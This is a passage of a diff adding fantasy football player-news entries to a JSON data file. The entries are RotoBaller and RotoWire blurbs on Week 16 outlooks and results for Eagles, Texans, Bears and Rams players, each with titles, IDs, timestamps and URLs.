+        "description": "Philadelphia Eagles running back Tank Bigsby rushed 12 times for 69 yards and a touchdown and lost 12 yards on his two receptions in his team's Week 16 loss to the Houston Texans on Thursday Night Football. Bigsby was actually out-carried by his backup, running back A.J. Dillon, but easily lapped his teammate efficiency-wise. Bigsby was the lone bright spot on a depressing offense in a miserable low-scoring game, which could lead the team to give him a greater touch share next week. In Week 17, Philadelphia will go on the road to face the San Francisco 49ers, though -- they have an excellent run defense that allows only 3.7 yards per carry to opposing rushers this season. They also hold opposing running backs to the third-fewest fantasy points per game in 2026. Considering this plus the committee backfield touch split from tonight, Bigsby should be firmly off the fantasy radar for Week 17.",
+        "title": "Tank Bigsby Efficient On The Ground, Scores Touchdown In Loss",
+        "topic_id": "1442054663594610688",
+        "url": "https://www.rotoballer.com/player-news/tank-bigsby-efficient-on-the-ground-scores-touchdown-in-loss/2030511"
+      },
+      "nfl_team": "PHI",
+      "player_id": "9225",
+      "player_name": "Tank Bigsby",
+      "position": "RB",
+      "published": 1798156613000,
+      "source": "rotoballer",
+      "source_key": "231902",
+      "story_id": "nfl|9225|rotoballer|231902|1798156613000",
+      "title": "Tank Bigsby Efficient On The Ground, Scores Touchdown In Loss",
+      "url": "https://www.rotoballer.com/player-news/tank-bigsby-efficient-on-the-ground-scores-touchdown-in-loss/2030511"
+    },
+    {
+      "analysis": null,
+      "description": "Chicago Bears tight end Colston Loveland will enter this Friday's matchup against the visiting Green Bay Packers without designation and should resume his typical workload. Loveland has missed the last three games and then some after injuring his knee in a stunning win over the Lions on Thanksgiving. The 22-year-old hasn't practiced in any capacity since sustaining the injury, but appears to be all systems go for this weekend's divisional tilt after a limited session followed by two full practices to close out the week of prep. It's possible that Loveland is slowly worked back in after an extended layoff. Furthermore, Green Bay has been an awful matchup for tight ends, allowing the fewest fantasy points per game to the position (8.9). As such, the University of Michigan alum will lose some value this week. Still, there's enough upside to justify keeping him amongst the top options, officially ranking as RotoBaller's PPR TE7 for the potential high-scoring affair.",
+      "metadata": {
+        "description": "Chicago Bears tight end Colston Loveland will enter this Friday's matchup against the visiting Green Bay Packers without designation and should resume his typical workload. Loveland has missed the last three games and then some after injuring his knee in a stunning win over the Lions on Thanksgiving. The 22-year-old hasn't practiced in any capacity since sustaining the injury, but appears to be all systems go for this weekend's divisional tilt after a limited session followed by two full practices to close out the week of prep. It's possible that Loveland is slowly worked back in after an extended layoff. Furthermore, Green Bay has been an awful matchup for tight ends, allowing the fewest fantasy points per game to the position (8.9). As such, the University of Michigan alum will lose some value this week. Still, there's enough upside to justify keeping him amongst the top options, officially ranking as RotoBaller's PPR TE7 for the potential high-scoring affair.",
+        "title": "Colston Loveland Regains TE1 Status in Return to Lineup",
+        "topic_id": "1442054663649136640",
+        "url": "https://www.rotoballer.com/player-news/colston-loveland-regains-te1-status-in-return-to-lineup/2030509"
+      },
+      "nfl_team": "CHI",
+      "player_id": "12517",
+      "player_name": "Colston Loveland",
+      "position": "TE",
+      "published": 1798156572000,
+      "source": "rotoballer",
+      "source_key": "231903",
+      "story_id": "nfl|12517|rotoballer|231903|1798156572000",
+      "title": "Colston Loveland Regains TE1 Status in Return to Lineup",
+      "url": "https://www.rotoballer.com/player-news/colston-loveland-regains-te1-status-in-return-to-lineup/2030509"
+    },
     {
       "analysis": "Dell sustained an injury on Sunday that he couldn't shake in time. In his absence, Marvin Harrison Jr. and Xavier Hutchinson will likely take on the majority of his work. However, it's fair to wonder how valuable those additional opportunities will be given the bad weather expected for this game.",
       "description": "Tank Dell (abdomen) is inactive for the Texans' Thursday night contest against the Eagles.",
@@ -129,6 +421,246 @@
       "story_id": "nfl|9502|rotowire|655085|1798156362000",
       "title": "Tank Dell - Inactive Thursday night",
       "url": null
+    },
+    {
+      "analysis": null,
+      "description": "Philadelphia Eagles wide receiver DeVonta Smith caught just four passes for 44 yards and no scores on seven targets in his team's Week 16 loss to the Houston Texans on Thursday. Smith shouldn't shoulder much blame for his minimal production, as Eagles starting quarterback Tanner McKee completed just 14 passes for a paltry 119 yards on the night. He tied for the team lead in targets with WR Makai Lemon, but neither were able to make big plays. Smith's fantasy value has plummeted due to the quarterback injuries the Eagles have faced, and McKee isn't likely to have a huge game in Week 17 against the tough San Francisco 49ers defense. Smith can be benched next week, as the Eagles passing offense looks like one of the worst in the league. It's unlikely any of their pass-catchers will help fantasy managers win a championship matchup in their league.",
+      "metadata": {
+        "description": "Philadelphia Eagles wide receiver DeVonta Smith caught just four passes for 44 yards and no scores on seven targets in his team's Week 16 loss to the Houston Texans on Thursday. Smith shouldn't shoulder much blame for his minimal production, as Eagles starting quarterback Tanner McKee completed just 14 passes for a paltry 119 yards on the night. He tied for the team lead in targets with WR Makai Lemon, but neither were able to make big plays. Smith's fantasy value has plummeted due to the quarterback injuries the Eagles have faced, and McKee isn't likely to have a huge game in Week 17 against the tough San Francisco 49ers defense. Smith can be benched next week, as the Eagles passing offense looks like one of the worst in the league. It's unlikely any of their pass-catchers will help fantasy managers win a championship matchup in their league.",
+        "title": "DeVonta Smith Quiet In Low-Scoring Week 16 Loss",
+        "topic_id": "1442053405370486784",
+        "url": "https://www.rotoballer.com/player-news/devonta-smith-quiet-in-low-scoring-week-16-loss/2030507"
+      },
+      "nfl_team": "PHI",
+      "player_id": "7525",
+      "player_name": "DeVonta Smith",
+      "position": "WR",
+      "published": 1798156288000,
+      "source": "rotoballer",
+      "source_key": "231900",
+      "story_id": "nfl|7525|rotoballer|231900|1798156288000",
+      "title": "DeVonta Smith Quiet In Low-Scoring Week 16 Loss",
+      "url": "https://www.rotoballer.com/player-news/devonta-smith-quiet-in-low-scoring-week-16-loss/2030507"
+    },
+    {
+      "analysis": null,
+      "description": "Los Angeles Rams tight end Tyler Higbee spent several weeks on the streaming radar, but a lack of production has caused his stock to take a hit ahead of Friday's Week 16 contest against the Seattle Seahawks. At one point this year, Higbee was seen as a potential candidate to be Matthew Stafford's favorite target with receivers Puka Nacua (knee) and Davante Adams (hamstring) sidelined. Instead, the veteran hasn't even been able to produce as the best tight end on his own team, repeatedly getting out-produced by Colby Parkinson. As it stands, Higbee has posted fewer than 7.0 PPR points in eight of his last nine games. During that span, he ranks as the overall TE41 with just 18 catches, 168 yards, and one touchdown. In addition to the poor track record recently, he gets a challenging matchup this week in the form of the Seattle Seahawks. Seattle has allowed the ninth-fewest yards, ninth-fewest touchdowns, and ninth-fewest fantasy points to tight ends in 2026. He ranks as RotoBaller's TE27 this week and can be left on waivers in most fantasy football leagues.",
+      "metadata": {
+        "description": "Los Angeles Rams tight end Tyler Higbee spent several weeks on the streaming radar, but a lack of production has caused his stock to take a hit ahead of Friday's Week 16 contest against the Seattle Seahawks. At one point this year, Higbee was seen as a potential candidate to be Matthew Stafford's favorite target with receivers Puka Nacua (knee) and Davante Adams (hamstring) sidelined. Instead, the veteran hasn't even been able to produce as the best tight end on his own team, repeatedly getting out-produced by Colby Parkinson. As it stands, Higbee has posted fewer than 7.0 PPR points in eight of his last nine games. During that span, he ranks as the overall TE41 with just 18 catches, 168 yards, and one touchdown. In addition to the poor track record recently, he gets a challenging matchup this week in the form of the Seattle Seahawks. Seattle has allowed the ninth-fewest yards, ninth-fewest touchdowns, and ninth-fewest fantasy points to tight ends in 2026. He ranks as RotoBaller's TE27 this week and can be left on waivers in most fantasy football leagues.",
+        "title": "Tyler Higbee No Longer a Tempting Tight End in Fantasy Football",
+        "topic_id": "1442053405378875392",
+        "url": "https://www.rotoballer.com/player-news/tyler-higbee-no-longer-a-tempting-tight-end-in-fantasy-football/2030505"
+      },
+      "nfl_team": "LAR",
+      "player_id": "3271",
+      "player_name": "Tyler Higbee",
+      "position": "TE",
+      "published": 1798156272000,
+      "source": "rotoballer",
+      "source_key": "231901",
+      "story_id": "nfl|3271|rotoballer|231901|1798156272000",
+      "title": "Tyler Higbee No Longer a Tempting Tight End in Fantasy Football",
+      "url": "https://www.rotoballer.com/player-news/tyler-higbee-no-longer-a-tempting-tight-end-in-fantasy-football/2030505"
+    },
+    {
+      "analysis": null,
+      "description": "Chicago Bears running back D'Andre Swift should benefit from an excellent fantasy matchup in the team's home contest with the division-rival Green Bay Packers. Swift came through for owners in last weekend's loss to Buffalo despite tying his lowest carry total of the campaign (nine). In fact, he tied teammate Kyle Monangai's rush attempts in each of his previous two appearances. For what it's worth, he missed the game in between while dealing with a knee injury, so the reduced workload may be because he's at less than 100%. That said, Monangai has proven to be the more efficient rusher and may steadily assume a larger role. Rushing workload concerns aside, the seventh-year pro is positioned nicely in Week 16 against a Packers defense that's allowed the seventh-most fantasy points per game to RBs (23.6). Even if Swift is losing ground to his backfield mate in Chicago's rushing attack, he's been involved enough through the air to continue yielding positive results for owners. The former Georgia Bulldog clocks in as RotoBaller's PPR RB14 for the weekend's slate.",
+      "metadata": {
+        "description": "Chicago Bears running back D'Andre Swift should benefit from an excellent fantasy matchup in the team's home contest with the division-rival Green Bay Packers. Swift came through for owners in last weekend's loss to Buffalo despite tying his lowest carry total of the campaign (nine). In fact, he tied teammate Kyle Monangai's rush attempts in each of his previous two appearances. For what it's worth, he missed the game in between while dealing with a knee injury, so the reduced workload may be because he's at less than 100%. That said, Monangai has proven to be the more efficient rusher and may steadily assume a larger role. Rushing workload concerns aside, the seventh-year pro is positioned nicely in Week 16 against a Packers defense that's allowed the seventh-most fantasy points per game to RBs (23.6). Even if Swift is losing ground to his backfield mate in Chicago's rushing attack, he's been involved enough through the air to continue yielding positive results for owners. The former Georgia Bulldog clocks in as RotoBaller's PPR RB14 for the weekend's slate.",
+        "title": "D'Andre Swift Remains an RB2 Despite Declining Workload",
+        "topic_id": "1442055922238132224",
+        "url": "https://www.rotoballer.com/player-news/dandre-swift-remains-an-rb2-despite-declining-workload/2030503"
+      },
+      "nfl_team": "CHI",
+      "player_id": "6790",
+      "player_name": "D'Andre Swift",
+      "position": "RB",
+      "published": 1798156031000,
+      "source": "rotoballer",
+      "source_key": "231907",
+      "story_id": "nfl|6790|rotoballer|231907|1798156031000",
+      "title": "D'Andre Swift Remains an RB2 Despite Declining Workload",
+      "url": "https://www.rotoballer.com/player-news/dandre-swift-remains-an-rb2-despite-declining-workload/2030503"
+    },
+    {
+      "analysis": null,
+      "description": "Los Angeles Rams wide receiver Konata Mumpfield will look to build on his existing momentum during Friday's Week 16 matchup against the Seattle Seahawks. Mumpfield has stepped up as Matthew Stafford's favorite target with Puka Nacua (knee) and Davante Adams (hamstring) sidelined, and he has also solidified himself as the only Rams wide receiver worth rostering in fantasy football. The 24-year-old has played at least 85% of the offensive snaps in each of his last four games, totaling 18 catches, 194 yards, and one touchdown during that span. Over that four-week window, he ranks as the WR33 in PPR scoring. He has been particularly productive over the last two games, tallying 11 catches on 13 targets. We would not be shocked if Mumpfield cools off a little bit, since this week's matchup against the Seahawks is much tougher than last week's matchup against the Cowboys. After all, Seattle has allowed the second-fewest catches, fewest yards, and second-fewest fantasy points to wide receivers in 2026. As a result, Mumpfield has slipped down to WR54 in RotoBaller's latest Week 16 fantasy rankings. He still has some WR3/flex appeal in 14+ team leagues, but his ceiling and floor in most formats are both significantly lower against the Seahawks.",
+      "metadata": {
+        "description": "Los Angeles Rams wide receiver Konata Mumpfield will look to build on his existing momentum during Friday's Week 16 matchup against the Seattle Seahawks. Mumpfield has stepped up as Matthew Stafford's favorite target with Puka Nacua (knee) and Davante Adams (hamstring) sidelined, and he has also solidified himself as the only Rams wide receiver worth rostering in fantasy football. The 24-year-old has played at least 85% of the offensive snaps in each of his last four games, totaling 18 catches, 194 yards, and one touchdown during that span. Over that four-week window, he ranks as the WR33 in PPR scoring. He has been particularly productive over the last two games, tallying 11 catches on 13 targets. We would not be shocked if Mumpfield cools off a little bit, since this week's matchup against the Seahawks is much tougher than last week's matchup against the Cowboys. After all, Seattle has allowed the second-fewest catches, fewest yards, and second-fewest fantasy points to wide receivers in 2026. As a result, Mumpfield has slipped down to WR54 in RotoBaller's latest Week 16 fantasy rankings. He still has some WR3/flex appeal in 14+ team leagues, but his ceiling and floor in most formats are both significantly lower against the Seahawks.",
+        "title": "Konata Mumpfield Looks to Stay Productive in Seattle",
+        "topic_id": "1442050888586768384",
+        "url": "https://www.rotoballer.com/player-news/konata-mumpfield-looks-to-stay-productive-in-seattle/2030497"
+      },
+      "nfl_team": "LAR",
+      "player_id": "12718",
+      "player_name": "Konata Mumpfield",
+      "position": "WR",
+      "published": 1798155574000,
+      "source": "rotoballer",
+      "source_key": "231897",
+      "story_id": "nfl|12718|rotoballer|231897|1798155574000",
+      "title": "Konata Mumpfield Looks to Stay Productive in Seattle",
+      "url": "https://www.rotoballer.com/player-news/konata-mumpfield-looks-to-stay-productive-in-seattle/2030497"
+    },
+    {
+      "analysis": null,
+      "description": "Houston Texans wide receiver Nico Collins is his team's WR1 on paper, allegedly, but his Week 16 performance would lead you to believe he's not a factor in the game plan. He caught just three passes for eight yards and was targeted five times, behind both WRs Xavier Hutchinson and Marvin Harrison Jr. Texans quarterback C.J. Stroud hardly cracked 100 passing yards in the win, so it's not surprising at least one of his receivers had a poor game, but 3.8 PPR fantasy points is shocking for such a talented receiver as Collins. Texans offensive coordinator Nick Caley's passing game tends to be diffuse and not geared towards ensuring No. 12 is heavily involved, which will be a problem for fantasy football next week in a tough road matchup with the Green Bay Packers. It's hard to blame fantasy managers who want to bench him in Week 17 -- if you've made the championship in your league or want to avoid being the Toilet Bowl champion, you'll be fine leaving him out of your starting lineup.",
+      "metadata": {
+        "description": "Houston Texans wide receiver Nico Collins is his team's WR1 on paper, allegedly, but his Week 16 performance would lead you to believe he's not a factor in the game plan. He caught just three passes for eight yards and was targeted five times, behind both WRs Xavier Hutchinson and Marvin Harrison Jr. Texans quarterback C.J. Stroud hardly cracked 100 passing yards in the win, so it's not surprising at least one of his receivers had a poor game, but 3.8 PPR fantasy points is shocking for such a talented receiver as Collins. Texans offensive coordinator Nick Caley's passing game tends to be diffuse and not geared towards ensuring No. 12 is heavily involved, which will be a problem for fantasy football next week in a tough road matchup with the Green Bay Packers. It's hard to blame fantasy managers who want to bench him in Week 17 -- if you've made the championship in your league or want to avoid being the Toilet Bowl champion, you'll be fine leaving him out of your starting lineup.",
+        "title": "Nico Collins Busts In Week 16, Hardly Involved In Offense In Win",
+        "topic_id": "1442049629968437248",
+        "url": "https://www.rotoballer.com/player-news/nico-collins-busts-in-week-16-hardly-involved-in-offense-in-win/2030495"
+      },
+      "nfl_team": "HOU",
+      "player_id": "7569",
+      "player_name": "Nico Collins",
+      "position": "WR",
+      "published": 1798155531000,
+      "source": "rotoballer",
+      "source_key": "231893",
+      "story_id": "nfl|7569|rotoballer|231893|1798155531000",
+      "title": "Nico Collins Busts In Week 16, Hardly Involved In Offense In Win",
+      "url": "https://www.rotoballer.com/player-news/nico-collins-busts-in-week-16-hardly-involved-in-offense-in-win/2030495"
+    },
+    {
+      "analysis": null,
+      "description": "Chicago Bears wide receiver Rome Odunze is a fringe top option for his team's home meeting with the Green Bay Packers this Friday. The 24-year-old continued his second-half tear in a loss to the Bills in Week 15, notching another 100-plus-yard performance - his second in three games. It's been quite the stretch for Odunze, who has been the WR10 in PPR formats since a Week 8 win against Seattle. He's corralled no fewer than four targets an outing over the sample, punishing opposing defenses in the intermediate and deep areas of the field. In Week 16, the Utah native is primed for another productive performance against the division-rival Packers. Green Bay held Odunze in check in their last meeting (3/40), though quarterback Caleb Williams was unavailable, as he sat out with a hamstring injury. With Williams in tow for Friday's matchup, things should look different this time. The Pack has been stout against opposing pass attacks (190.8 yards per game) but favorable to fantasy wideouts, yielding a top-10 points-per-game figure for the position (32.1). As such, Odunze will land as RotoBaller's PPR WR13 for the weekend.",
+      "metadata": {
+        "description": "Chicago Bears wide receiver Rome Odunze is a fringe top option for his team's home meeting with the Green Bay Packers this Friday. The 24-year-old continued his second-half tear in a loss to the Bills in Week 15, notching another 100-plus-yard performance - his second in three games. It's been quite the stretch for Odunze, who has been the WR10 in PPR formats since a Week 8 win against Seattle. He's corralled no fewer than four targets an outing over the sample, punishing opposing defenses in the intermediate and deep areas of the field. In Week 16, the Utah native is primed for another productive performance against the division-rival Packers. Green Bay held Odunze in check in their last meeting (3/40), though quarterback Caleb Williams was unavailable, as he sat out with a hamstring injury. With Williams in tow for Friday's matchup, things should look different this time. The Pack has been stout against opposing pass attacks (190.8 yards per game) but favorable to fantasy wideouts, yielding a top-10 points-per-game figure for the position (32.1). As such, Odunze will land as RotoBaller's PPR WR13 for the weekend.",
+        "title": "Rome Odunze Should Continue Rolling Vs. Green Bay",
+        "topic_id": "1442049629964242944",
+        "url": "https://www.rotoballer.com/player-news/rome-odunze-should-continue-rolling-vs-gb/2030493"
+      },
+      "nfl_team": "CHI",
+      "player_id": "11620",
+      "player_name": "Rome Odunze",
+      "position": "WR",
+      "published": 1798155311000,
+      "source": "rotoballer",
+      "source_key": "231894",
+      "story_id": "nfl|11620|rotoballer|231894|1798155311000",
+      "title": "Rome Odunze Should Continue Rolling Vs. Green Bay",
+      "url": "https://www.rotoballer.com/player-news/rome-odunze-should-continue-rolling-vs-gb/2030493"
+    },
+    {
+      "analysis": null,
+      "description": "Los Angeles Rams running back Kyren Williams got back on the fantasy radar with a touchdown last week, but he may have trouble maintaining that level of production during Friday's Week 16 contest against the Seattle Seahawks. The Rams' backfield dynamic shifted during their Week 11 bye; when they returned to action in Week 12, it was reported that Williams was dealing with turf toe, allowing Blake Corum to occupy the primary ball-carrier role and never look back. Williams' snap share reached a season-low mark of 42% last week, although he was still able to capitalize on a favorable matchup against the Cowboys with 34 rushing yards, three catches, 15 receiving yards, and a touchdown. His path to success this week is far more murky, mostly due to the fact that he's facing a much tougher matchup. The Seahawks' run defense has been quite stingy, allowing the second-fewest rushing yards and third-fewest fantasy points to running backs in 2026. Williams enters this week as a touchdown-dependent RB3/flex with a lower floor if he's unable to find the end zone. He ranks as the overall RB37 in RotoBaller's Week 16 fantasy rankings, while Corum checks in at RB10.",
+      "metadata": {
+        "description": "Los Angeles Rams running back Kyren Williams got back on the fantasy radar with a touchdown last week, but he may have trouble maintaining that level of production during Friday's Week 16 contest against the Seattle Seahawks. The Rams' backfield dynamic shifted during their Week 11 bye; when they returned to action in Week 12, it was reported that Williams was dealing with turf toe, allowing Blake Corum to occupy the primary ball-carrier role and never look back. Williams' snap share reached a season-low mark of 42% last week, although he was still able to capitalize on a favorable matchup against the Cowboys with 34 rushing yards, three catches, 15 receiving yards, and a touchdown. His path to success this week is far more murky, mostly due to the fact that he's facing a much tougher matchup. The Seahawks' run defense has been quite stingy, allowing the second-fewest rushing yards and third-fewest fantasy points to running backs in 2026. Williams enters this week as a touchdown-dependent RB3/flex with a lower floor if he's unable to find the end zone. He ranks as the overall RB37 in RotoBaller's Week 16 fantasy rankings, while Corum checks in at RB10.",
+        "title": "Kyren Williams a Fringe RB3 Against Seahawks' Strong Run Defense",
+        "topic_id": "1442049630022963200",
+        "url": "https://www.rotoballer.com/player-news/kyren-williams-a-fringe-rb3-against-seahawks-strong-run-defense/2030491"
+      },
+      "nfl_team": "LAR",
+      "player_id": "8150",
+      "player_name": "Kyren Williams",
+      "position": "RB",
+      "published": 1798155256000,
+      "source": "rotoballer",
+      "source_key": "231895",
+      "story_id": "nfl|8150|rotoballer|231895|1798155256000",
+      "title": "Kyren Williams a Fringe RB3 Against Seahawks' Strong Run Defense",
+      "url": "https://www.rotoballer.com/player-news/kyren-williams-a-fringe-rb3-against-seahawks-strong-run-defense/2030491"
+    },
+    {
+      "analysis": null,
+      "description": "Houston Texans wide receiver Marvin Harrison Jr. had his biggest game of the season in a Week 16 win over the Philadelphia Eagles. He was targeted eight times, easily the most of any Texans wideout, and snagged six of those passes for 66 yards and a touchdown. His 18.6 PPR fantasy points were particularly impressive considering Texans quarterback C.J. Stroud only threw for 114 yards in the low-scoring affair. Harrison looked like the clear WR1 for Houston this game, as no other Texans pass-catcher was targeted more than six times. The performance should help him gain a greater target share moving forward, though Houston's offense frustratingly distributes passes enough that it's hard for any one player to put together consistent stretches of good fantasy production. Harrison faces a tougher pass defense next week on the road against the Green Bay Packers, but moves into WR3/flex territory thanks to tonight's effort.",
+      "metadata": {
+        "description": "Houston Texans wide receiver Marvin Harrison Jr. had his biggest game of the season in a Week 16 win over the Philadelphia Eagles. He was targeted eight times, easily the most of any Texans wideout, and snagged six of those passes for 66 yards and a touchdown. His 18.6 PPR fantasy points were particularly impressive considering Texans quarterback C.J. Stroud only threw for 114 yards in the low-scoring affair. Harrison looked like the clear WR1 for Houston this game, as no other Texans pass-catcher was targeted more than six times. The performance should help him gain a greater target share moving forward, though Houston's offense frustratingly distributes passes enough that it's hard for any one player to put together consistent stretches of good fantasy production. Harrison faces a tougher pass defense next week on the road against the Green Bay Packers, but moves into WR3/flex territory thanks to tonight's effort.",
+        "title": "Marvin Harrison Jr. Leads Team In Receiving, Scores Touchdown In Win",
+        "topic_id": "1442049630039740416",
+        "url": "https://www.rotoballer.com/player-news/marvin-harrison-jr-leads-team-in-receiving-scores-touchdown-in-win/2030489"
+      },
+      "nfl_team": "HOU",
+      "player_id": "11628",
+      "player_name": "Marvin Harrison Jr.",
+      "position": "WR",
+      "published": 1798155194000,
+      "source": "rotoballer",
+      "source_key": "231896",
+      "story_id": "nfl|11628|rotoballer|231896|1798155194000",
+      "title": "Marvin Harrison Jr. Leads Team In Receiving, Scores Touchdown In Win",
+      "url": "https://www.rotoballer.com/player-news/marvin-harrison-jr-leads-team-in-receiving-scores-touchdown-in-win/2030489"
+    },
+    {
+      "analysis": null,
+      "description": "Los Angeles Rams running back Blake Corum has established himself as the No. 1 option out of the backfield, and he should remain in the lead-back role for Friday's Week 16 matchup against the Seattle Seahawks. Corum has been one of the best bright spots during the second half of the season, emerging as a league-winner for many fantasy managers. He has scored at least 11.8 PPR points in each of his last 10 games, ranking as the overall RB7 during that span. The backfield dynamic really started to shift after the Rams' Week 11 bye; when the Rams returned to action in Week 12, Corum led the way due to Kyren Williams' turf toe injury. Corum has played at least 81% of the snaps in two of his last three games, and he's coming off a remarkable game against the Cowboys in which he tallied 29 touches, 154 scrimmage yards, and one touchdown. To be fair, this week's matchup against the Seahawks will be much tougher than last week against Dallas. Seattle has allowed the second-fewest rushing yards and the third-fewest fantasy points to running backs in 2026. Nevertheless, we still expect Corum to operate as a top-12 fantasy running back, simply based on his volume, role, and recent track record. RotoBaller's experts agree, ranking him as the overall RB10 for Week 16. For context, Williams is all the way down at RB37.",
+      "metadata": {
+        "description": "Los Angeles Rams running back Blake Corum has established himself as the No. 1 option out of the backfield, and he should remain in the lead-back role for Friday's Week 16 matchup against the Seattle Seahawks. Corum has been one of the best bright spots during the second half of the season, emerging as a league-winner for many fantasy managers. He has scored at least 11.8 PPR points in each of his last 10 games, ranking as the overall RB7 during that span. The backfield dynamic really started to shift after the Rams' Week 11 bye; when the Rams returned to action in Week 12, Corum led the way due to Kyren Williams' turf toe injury. Corum has played at least 81% of the snaps in two of his last three games, and he's coming off a remarkable game against the Cowboys in which he tallied 29 touches, 154 scrimmage yards, and one touchdown. To be fair, this week's matchup against the Seahawks will be much tougher than last week against Dallas. Seattle has allowed the second-fewest rushing yards and the third-fewest fantasy points to running backs in 2026. Nevertheless, we still expect Corum to operate as a top-12 fantasy running back, simply based on his volume, role, and recent track record. RotoBaller's experts agree, ranking him as the overall RB10 for Week 16. For context, Williams is all the way down at RB37.",
+        "title": "Blake Corum Set to Remain in Lead-Back Role Against Seattle",
+        "topic_id": "1442048371798863872",
+        "url": "https://www.rotoballer.com/player-news/blake-corum-set-to-remain-in-lead-back-role-against-seattle/2030487"
+      },
+      "nfl_team": "LAR",
+      "player_id": "11586",
+      "player_name": "Blake Corum",
+      "position": "RB",
+      "published": 1798155071000,
+      "source": "rotoballer",
+      "source_key": "231891",
+      "story_id": "nfl|11586|rotoballer|231891|1798155071000",
+      "title": "Blake Corum Set to Remain in Lead-Back Role Against Seattle",
+      "url": "https://www.rotoballer.com/player-news/blake-corum-set-to-remain-in-lead-back-role-against-seattle/2030487"
+    },
+    {
+      "analysis": null,
+      "description": "Chicago Bears wide receiver Luther Burden III retains high-end fantasy value for a divisional tilt with the visiting Green Bay Packers. Burden recorded a bounce-back effort in last Saturday's loss to the Bills with a 6/92/1 line (eight targets). It was the first time the second-year pro out of Mizzou notched more than five receptions in a game since a win against the Buccaneers preceding a Week 10 bye - a stretch in which he's taken a backseat in the passing game despite tight end Colston Loveland being unavailable for three of the five matchups. Burden will face a tougher opponent on paper: a Packers defense that's held their opposition to 190.8 passing yards per game in 2026 (fourth-fewest). However, Green Bay is vulnerable to fantasy wideouts, while their scoring defense is just a tick above average (22.4 points per game). In all, Burden should continue to reap the benefits of a superb scheme and quarterback Caleb Williams' improved play, even with Loveland reentering the picture. The former 39th overall pick of the 2025 NFL Draft is RotoBaller's PPR WR12 for the weekend ahead.",
+      "metadata": {
+        "description": "Chicago Bears wide receiver Luther Burden III retains high-end fantasy value for a divisional tilt with the visiting Green Bay Packers. Burden recorded a bounce-back effort in last Saturday's loss to the Bills with a 6/92/1 line (eight targets). It was the first time the second-year pro out of Mizzou notched more than five receptions in a game since a win against the Buccaneers preceding a Week 10 bye - a stretch in which he's taken a backseat in the passing game despite tight end Colston Loveland being unavailable for three of the five matchups. Burden will face a tougher opponent on paper: a Packers defense that's held their opposition to 190.8 passing yards per game in 2026 (fourth-fewest). However, Green Bay is vulnerable to fantasy wideouts, while their scoring defense is just a tick above average (22.4 points per game). In all, Burden should continue to reap the benefits of a superb scheme and quarterback Caleb Williams' improved play, even with Loveland reentering the picture. The former 39th overall pick of the 2025 NFL Draft is RotoBaller's PPR WR12 for the weekend ahead.",
+        "title": "Luther Burden III a Fixture in Week 16 Lineups",
+        "topic_id": "1442048371798863873",
+        "url": "https://www.rotoballer.com/player-news/luther-burden-iii-a-fixture-in-week-16-lineups/2030485"
+      },
+      "nfl_team": "CHI",
+      "player_id": "12519",
+      "player_name": "Luther Burden III",
+      "position": "WR",
+      "published": 1798154900000,
+      "source": "rotoballer",
+      "source_key": "231892",
+      "story_id": "nfl|12519|rotoballer|231892|1798154900000",
+      "title": "Luther Burden III a Fixture in Week 16 Lineups",
+      "url": "https://www.rotoballer.com/player-news/luther-burden-iii-a-fixture-in-week-16-lineups/2030485"
+    },
+    {
+      "analysis": null,
+      "description": "Los Angeles Rams quarterback Matthew Stafford continues to be without his top targets entering Friday's Week 16 matchup against the Seattle Seahawks. Wide receiver Puka Nacua (knee) is done for the year, and the team opted not to activate veteran receiver Davante Adams (hamstring) from injured reserve for this week's game. As a result, he'll head into Friday's contest with a receiving corps led by wide receiver Konata Mumpfield and tight end Colby Parkinson. That's not very encouraging even during an average matchup, but it's particularly concerning given that the Rams have a tough matchup against the Seahawks this week. Seattle has the fifth-most interceptions in the NFL while allowing the fourth-fewest fantasy points to opposing quarterbacks in 2026. If Stafford could only muster 180 yards against the Cowboys' porous defense last week, there's no telling how low his floor will be against the Seahawks. He has fallen all the way down to QB31 in RotoBaller's Week 16 rankings and can be left on the bench in all fantasy leagues.",
+      "metadata": {
+        "description": "Los Angeles Rams quarterback Matthew Stafford continues to be without his top targets entering Friday's Week 16 matchup against the Seattle Seahawks. Wide receiver Puka Nacua (knee) is done for the year, and the team opted not to activate veteran receiver Davante Adams (hamstring) from injured reserve for this week's game. As a result, he'll head into Friday's contest with a receiving corps led by wide receiver Konata Mumpfield and tight end Colby Parkinson. That's not very encouraging even during an average matchup, but it's particularly concerning given that the Rams have a tough matchup against the Seahawks this week. Seattle has the fifth-most interceptions in the NFL while allowing the fourth-fewest fantasy points to opposing quarterbacks in 2026. If Stafford could only muster 180 yards against the Cowboys' porous defense last week, there's no telling how low his floor will be against the Seahawks. He has fallen all the way down to QB31 in RotoBaller's Week 16 rankings and can be left on the bench in all fantasy leagues.",
+        "title": "Matthew Stafford Heads Into Challenging Matchup Without Top Targets",
+        "topic_id": "1442045855119966208",
+        "url": "https://www.rotoballer.com/player-news/matthew-stafford-heads-into-challenging-matchup-without-top-targets/2030483"
+      },
+      "nfl_team": "LAR",
+      "player_id": "421",
+      "player_name": "Matthew Stafford",
+      "position": "QB",
+      "published": 1798154711000,
+      "source": "rotoballer",
+      "source_key": "231890",
+      "story_id": "nfl|421|rotoballer|231890|1798154711000",
+      "title": "Matthew Stafford Heads Into Challenging Matchup Without Top Targets",
+      "url": "https://www.rotoballer.com/player-news/matthew-stafford-heads-into-challenging-matchup-without-top-targets/2030483"
+    },
+    {
+      "analysis": null,
+      "description": "Chicago Bears quarterback Caleb Williams is slated for a productive outing despite a stiffer test in the visiting Green Bay Packers this Friday. Williams had one of his best outings of the campaign in Week 15's high-scoring loss to the Bills. The 25-year-old former first-overall pick posted a career-high 391 passing yards, continuing a six-game streak with multiple touchdowns. It's been a splendid third season with Chicago, though he'll face a more formidable pass defense in the fantasy semifinals. Green Bay has been porous against opposing rushing attacks, but they've clamped down in a big way through the air, yielding the fourth-fewest passing yards per game (190.8). A silver lining for Williams is that Green Bay has dealt with injuries in their secondary, so they'll be operating at less than 100%. Either way, the USC product's improvements, coupled with Chicago's offense's explosiveness, make him hard to sit, even in an unideal matchup. Williams ranks as RotoBaller's QB6 for the divisional clash.",
+      "metadata": {
